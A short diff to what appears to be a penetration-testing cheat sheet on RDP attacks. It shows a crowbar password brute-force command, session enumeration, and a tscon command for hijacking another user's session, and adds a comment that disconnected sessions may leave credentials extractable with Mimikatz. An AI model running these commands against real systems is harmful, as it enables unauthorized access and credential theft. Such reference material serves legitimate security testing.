@@ -1175,6 +1175,8 @@ test -s "$SHORTLIST" &amp;&amp; crowbar -b rdp -s $IP/32 -u user -C "$SHORTLIST"
 # List sessions FIRST — session 1 is frequently the wrong session (or does not exist):
 query user
 qwinsta
+# Disc = disconnected session: that user logged on and never logged off, so
+# their credential may still be in memory — Mimikatz route (needs local admin/SYSTEM).
 tscon &lt;ID&gt; /dest:console   # Hijack another user's session — use the real ID from above, not a hardcoded 1!
 </code></pre>
 </details>
